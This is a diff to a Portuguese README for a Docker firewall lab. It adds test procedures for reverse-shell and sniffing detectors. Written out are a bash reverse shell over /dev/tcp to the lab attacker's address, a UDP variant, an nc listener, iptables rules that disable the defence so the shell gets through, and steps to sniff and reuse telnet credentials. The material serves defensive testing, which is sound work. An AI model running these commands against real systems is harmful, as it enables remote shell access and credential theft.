@@ -4,8 +4,8 @@ Laboratório em containers Docker: atacante, cliente legítimo, firewall (Python
 servidor protegido (nginx + telnet) e monitorização (Loki + Grafana).
 Topologia completa em [`topologia.md`](topologia.md); versão curta em [`topologia_simplificada.md`](topologia_simplificada.md).
 
-> **Estado:** em construção. Já existem as redes, o servidor, a firewall (versão 0, aceita tudo), o cliente, o atacante e a monitorização (Loki, Grafana, enviador e probe).
-> Os restantes containers e o script pós-arranque ainda não estão no repositório.
+> **Estado (3 dez):** lab completo; firewall com a política base (deny por defeito) e os detetores de Reverse Shell e Sniffing.
+> Os outros ataques estão em curso (ver `pontodasituacao.md`).
 
 ## Estrutura
 
@@ -291,6 +291,86 @@ docker exec firewall tail -n 20 /var/log/firewall/eventos.jsonl
 No Grafana: `{job="firewall", event_type="action"}` mostra o início e o fim do bloqueio temporário.
 Os parâmetros (`LIG_NOVAS_TAXA`, `ICMP_TAXA`, `DENY_MAX`, `DENY_BLOCK_DUR`, `LOG_BLOQ_MAX`, ...) estão em `firewall/src/config.py`
 e podem ser mudados no `environment:` da firewall no `docker-compose.yml`.
+
+## Reverse Shell (detetor `detetores/reverse_shell.py`)
+
+Simula o servidor já comprometido (o comando que o hijacking injetaria). Depois de
+`docker restart firewall enviador && sudo ./scripts/pos_arranque.sh`:
+
+```bash
+# terminal 1: o atacante fica à escuta
+docker exec -it atacante nc -lnvp 9090
+# terminal 2: o "comando injetado", corrido no servidor
+docker exec servidor bash -c '/bin/bash -i > /dev/tcp/10.9.0.105/9090 0<&1 2>&1'
+#   esperado: "Connection refused" logo; o nc do atacante não recebe nada
+docker exec servidor bash -c 'echo teste > /dev/udp/10.9.0.105/9090'
+#   variante UDP: também bloqueada (o nc -lnuvp 9090 não recebe nada)
+
+# o atacante fica em temp block durante RSHELL_BLOCK_DUR (120 s):
+docker exec atacante curl -s --max-time 3 http://192.168.60.5/ || echo "bloqueado"
+# o cliente legítimo não é afetado:
+docker exec cliente curl -s --max-time 3 http://192.168.60.5/ >/dev/null && echo "cliente ok"
+# o ping 1.2.3.4 do Sniff-and-then-Spoof sai (sem resposta, porque o 1.2.3.4 não existe):
+docker exec servidor ping -c 2 1.2.3.4            # sem eventos "Reverse Shell"
+
+docker exec firewall grep -a '"Reverse Shell"' /var/log/firewall/eventos.jsonl | tail -n 5
+```
+
+No Grafana: `{job="firewall", attack="Reverse Shell"}`. Esperado: um `detection` crítico por destino,
+um `action` (temp block do destino) e os `decision` de reject.
+
+Medição **sem defesa** (a política base também recusa ligações do servidor, por isso é preciso
+abrir o caminho no iptables durante o teste, e tirar no fim):
+
+```bash
+docker exec firewall iptables -I FORWARD 1 -s 192.168.60.5 -d 10.9.0.105 -j ACCEPT
+docker exec firewall iptables -I FORWARD 1 -s 10.9.0.105 -d 192.168.60.5 -j ACCEPT
+# ... correr o ataque: o nc do atacante recebe a shell ...
+docker exec firewall iptables -D FORWARD -s 192.168.60.5 -d 10.9.0.105 -j ACCEPT
+docker exec firewall iptables -D FORWARD -s 10.9.0.105 -d 192.168.60.5 -j ACCEPT
+```
+
+## Sniffing (detetor `detetores/sniffing.py`)
+
+O sniffer é passivo: a firewall não o vê. Deteta a **exposição** (password telnet em claro,
+alerta médio, "Detected only") e trava o **uso** das credenciais roubadas: depois de um login,
+o utilizador fica associado ao MAC que o fez durante `SNIFF_EXPOSTA_DUR` (3600 s);
+um login com o mesmo utilizador a partir de outro MAC leva drop,
+temp block do MAC durante `SNIFF_BLOCK_DUR` (300 s) e alerta alto ("Stopped").
+A password nunca é escrita nos eventos (só o nome do utilizador).
+
+Depois de `docker restart firewall enviador && sudo ./scripts/pos_arranque.sh`:
+
+```bash
+# terminal 1: o atacante faz sniffing (TP1 2.1C)
+docker exec -it atacante python3 /opt/ataques/sniffing.py
+# terminal 2: o cliente faz login (seed / dees) e sai com "exit"
+docker exec -it cliente telnet 192.168.60.5
+#   esperado no terminal 1: "10.9.0.5:... escreveu: seed" e "... escreveu: dees" (o sniffing resulta)
+#   esperado na firewall: um "detection" médio (password em claro)
+docker exec firewall grep -a '"Sniffing"' /var/log/firewall/eventos.jsonl | tail -n 3
+docker exec firewall grep -ac dees /var/log/firewall/eventos.jsonl   # tem de dar 0
+
+# terminal 2: o atacante usa a password roubada
+docker exec -it atacante telnet 192.168.60.5
+#   esperado: aparece "login:", escreve-se seed + Enter e a sessão fica pendurada (drop);
+#   sair com Ctrl+] e "quit"
+docker exec firewall grep -a '"Sniffing"' /var/log/firewall/eventos.jsonl | tail -n 3
+#   esperado: "detection" alto (credenciais usadas a partir de outra origem, outcome Stopped)
+#   e "action" (temp block do MAC do atacante durante 300 s)
+docker exec atacante curl -s --max-time 3 http://192.168.60.5/ || echo "bloqueado"
+docker exec cliente curl -s --max-time 3 http://192.168.60.5/ >/dev/null && echo "cliente ok"
+docker exec -it cliente telnet 192.168.60.5    # o cliente continua a entrar
+```
+
+No Grafana: `{job="firewall", attack="Sniffing"}`. Com o gerador (`scripts/medir.sh`) a correr,
+aparece um `detection` médio a cada login telnet (30 s): M1 = logins em claro com alerta.
+
+Medição **sem defesa** (só deteta, o login do atacante entra): pôr `- SNIFF_REUSO_BLOQ=0` no
+`environment:` da firewall no `docker-compose.yml`, `docker-compose up -d firewall` e
+`sudo ./scripts/pos_arranque.sh`; repetir o login do atacante (entra na shell, e o evento alto sai com
+outcome "Detected only"). No fim tirar a linha e voltar a fazer `up -d`.
+Para tirar o bloqueio antes dos 300 s (ex.: entre testes de outros ataques): `docker restart firewall enviador && sudo ./scripts/pos_arranque.sh`.
 
 ## Problemas conhecidos
 
